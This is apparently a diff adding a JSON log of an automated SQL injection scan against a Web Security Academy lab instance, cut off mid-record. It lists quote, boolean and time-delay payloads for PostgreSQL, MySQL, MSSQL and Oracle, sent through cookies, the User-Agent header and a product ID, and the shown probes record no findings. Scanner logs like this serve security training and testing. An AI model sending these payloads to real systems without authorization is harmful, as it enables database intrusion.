@@ -1,0 +1,1011 @@
+{
+ "key": "sqli-oob-exfil",
+ "family": "sql_injection",
+ "started_at": "2026-12-14T22:14:28+0700",
+ "instance": "https://0aa2007304b8a8bd848fcc27005e00d3.web-security-academy.net",
+ "requests": [
+  {
+   "name": "trang_chu",
+   "transaction": {
+    "request": {
+     "method": "GET",
+     "url": "https://0aa2007304b8a8bd848fcc27005e00d3.web-security-academy.net/",
+     "headers": {
+      "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+      "Accept-Encoding": "identity",
+      "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+      "Connection": "keep-alive",
+      "Cookie": "TrackingId=681WjfZRKSrovl6h; session=[che]",
+      "Host": "0aa2007304b8a8bd848fcc27005e00d3.web-security-academy.net"
+     },
+     "body": null
+    },
+    "response": {
+     "status_code": 200,
+     "length": 11469,
+     "location": null
+    }
+   },
+   "inputs": [
+    {
+     "input_id": "cookie:TrackingId:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    },
+    {
+     "input_id": "cookie:session:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    },
+    {
+     "input_id": "header:User-Agent:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    }
+   ],
+   "probes": [
+    {
+     "family": "sql_injection",
+     "input_ids": [
+      "cookie:TrackingId:1"
+     ],
+     "http": 200,
+     "elapsed_ms": 8283,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 8,
+       "inputs": [
+        {
+         "input_id": "cookie:TrackingId:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 1042,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "681WjfZRKSrovl6h'",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 1016,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 3,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "681WjfZRKSrovl6h' AND '1'='1",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 974,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 4,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "681WjfZRKSrovl6h' AND '1'='2",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 1032,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 5,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM pg_sleep(3))||'",
+         "sent_value": "681WjfZRKSrovl6h'||(SELECT '' FROM pg_sleep(3))||'",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 1082,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 6,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "sent_value": "681WjfZRKSrovl6h'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 1114,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 7,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'; WAITFOR DELAY '0:0:3'--",
+         "sent_value": "681WjfZRKSrovl6h'; WAITFOR DELAY '0:0:3'--",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 1011,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 8,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "sent_value": "681WjfZRKSrovl6h'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 969,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        }
+       ],
+       "limitations": []
+      },
+      "knowledge": [],
+      "knowledge_retriever": null
+     }
+    },
+    {
+     "family": "sql_injection",
+     "input_ids": [
+      "cookie:session:1"
+     ],
+     "http": 200,
+     "elapsed_ms": 9130,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 8,
+       "inputs": [
+        {
+         "input_id": "cookie:session:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 1145,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "[original value]'",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 1054,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 3,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "[original value]' AND '1'='1",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 1060,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 4,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "[original value]' AND '1'='2",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 1334,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 5,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM pg_sleep(3))||'",
+         "sent_value": "[original value]'||(SELECT '' FROM pg_sleep(3))||'",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 1253,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 6,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "sent_value": "[original value]'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 1078,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 7,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'; WAITFOR DELAY '0:0:3'--",
+         "sent_value": "[original value]'; WAITFOR DELAY '0:0:3'--",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 1127,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 8,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "sent_value": "[original value]'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 1038,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        }
+       ],
+       "limitations": []
+      },
+      "knowledge": [],
+      "knowledge_retriever": null
+     }
+    },
+    {
+     "family": "sql_injection",
+     "input_ids": [
+      "header:User-Agent:1"
+     ],
+     "http": 200,
+     "elapsed_ms": 8396,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 8,
+       "inputs": [
+        {
+         "input_id": "header:User-Agent:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 1032,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36'",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 1053,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 3,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36' AND '1'='1",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 1041,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 4,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36' AND '1'='2",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 1048,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 5,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM pg_sleep(3))||'",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36'||(SELECT '' FROM pg_sleep(3))||'",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 1007,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 6,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 976,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 7,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'; WAITFOR DELAY '0:0:3'--",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36'; WAITFOR DELAY '0:0:3'--",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 1066,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 8,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11469,
+         "response_time_ms": 1135,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        }
+       ],
+       "limitations": []
+      },
+      "knowledge": [],
+      "knowledge_retriever": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "trang_san_pham",
+   "transaction": {
+    "request": {
+     "method": "GET",
+     "url": "https://0aa2007304b8a8bd848fcc27005e00d3.web-security-academy.net/product?productId=1",
+     "headers": {
+      "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+      "Accept-Encoding": "identity",
+      "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+      "Connection": "keep-alive",
+      "Cookie": "TrackingId=681WjfZRKSrovl6h; session=[che]",
+      "Host": "0aa2007304b8a8bd848fcc27005e00d3.web-security-academy.net"
+     },
+     "body": null
+    },
+    "response": {
+     "status_code": 200,
+     "length": 4324,
+     "location": null
+    }
+   },
+   "inputs": [
+    {
+     "input_id": "query:productId:1",
+     "testable": true,
+     "suggested": true,
+     "data_type": "integer"
+    },
+    {
+     "input_id": "cookie:TrackingId:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    },
+    {
+     "input_id": "cookie:session:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    },
+    {
+     "input_id": "header:User-Agent:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    }
+   ],
+   "probes": [
+    {
+     "family": "sql_injection",
+     "input_ids": [
+      "query:productId:1"
+     ],
+     "http": 200,
+     "elapsed_ms": 6368,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 6,
+       "inputs": [
+        {
+         "input_id": "query:productId:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 1031,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "1'",
+         "request_line": "GET /product?productId=1%27",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1014,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 3,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "1' AND '1'='1",
+         "request_line": "GET /product?productId=1%27+AND+%271%27%3D%271",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1227,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 4,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "1' AND '1'='2",
+         "request_line": "GET /product?productId=1%27+AND+%271%27%3D%272",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1032,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 5,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "numeric_true",
+         "payload": " AND 1=1",
+         "sent_value": "1 AND 1=1",
+         "request_line": "GET /product?productId=1+AND+1%3D1",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1019,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 6,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "numeric_false",
+         "payload": " AND 1=2",
+         "sent_value": "1 AND 1=2",
+         "request_line": "GET /product?productId=1+AND+1%3D2",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1020,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        }
+       ],
+       "limitations": []
+      },
+      "knowledge": [],
+      "knowledge_retriever": null
+     }
+    },
+    {
+     "family": "sql_injection",
+     "input_ids": [
+      "cookie:TrackingId:1"
+     ],
+     "http": 200,
+     "elapsed_ms": 8476,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 8,
+       "inputs": [
+        {
+         "input_id": "cookie:TrackingId:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 1035,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "681WjfZRKSrovl6h'",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 1014,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 3,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "681WjfZRKSrovl6h' AND '1'='1",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 998,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 4,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "681WjfZRKSrovl6h' AND '1'='2",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 1082,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 5,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM pg_sleep(3))||'",
+         "sent_value": "681WjfZRKSrovl6h'||(SELECT '' FROM pg_sleep(3))||'",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 1035,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 6,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "sent_value": "681WjfZRKSrovl6h'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 1132,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 7,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'; WAITFOR DELAY '0:0:3'--",
+         "sent_value": "681WjfZRKSrovl6h'; WAITFOR DELAY '0:0:3'--",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 1077,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 8,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "sent_value": "681WjfZRKSrovl6h'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 1072,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        }
+       ],
+       "limitations": []
+      },
+      "knowledge": [],
+      "knowledge_retriever": null
+     }
+    },
+    {
+     "family": "sql_injection",
+     "input_ids": [
+      "cookie:session:1"
+     ],
+     "http": 200,
+     "elapsed_ms": 8537,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 8,
+       "inputs": [
+        {
+         "input_id": "cookie:session:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 1080,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "[original value]'",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 1041,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 3,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "[original value]' AND '1'='1",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 1063,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 4,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "[original value]' AND '1'='2",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 1041,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 5,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM pg_sleep(3))||'",
+         "sent_value": "[original value]'||(SELECT '' FROM pg_sleep(3))||'",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 1133,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 6,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "sent_value": "[original value]'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 996,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 7,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'; WAITFOR DELAY '0:0:3'--",
+         "sent_value": "[original value]'; WAITFOR DELAY '0:0:3'--",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 1055,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 8,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "sent_value": "[original value]'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 1100,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        }
+       ],
+       "limitations": []
+      },
+      "knowledge": [],
+      "knowledge_retriever": null
+     }
+    },
+    {
+     "family": "sql_injection",
+     "input_ids": [
+      "header:User-Agent:1"
+     ],
+     "http": 200,
+     "elapsed_ms": 8475,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 8,
+       "inputs": [
+        {
+         "input_id": "header:User-Agent:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 997,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36'",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 1167,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 3,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36' AND '1'='1",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 1169,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 4,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36' AND '1'='2",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 937,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 5,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM pg_sleep(3))||'",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36'||(SELECT '' FROM pg_sleep(3))||'",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 1083,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 6,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 1026,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 7,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'; WAITFOR DELAY '0:0:3'--",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36'; WAITFOR DELAY '0:0:3'--",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 1028,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 8,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4324,
+         "response_time_ms": 1035,
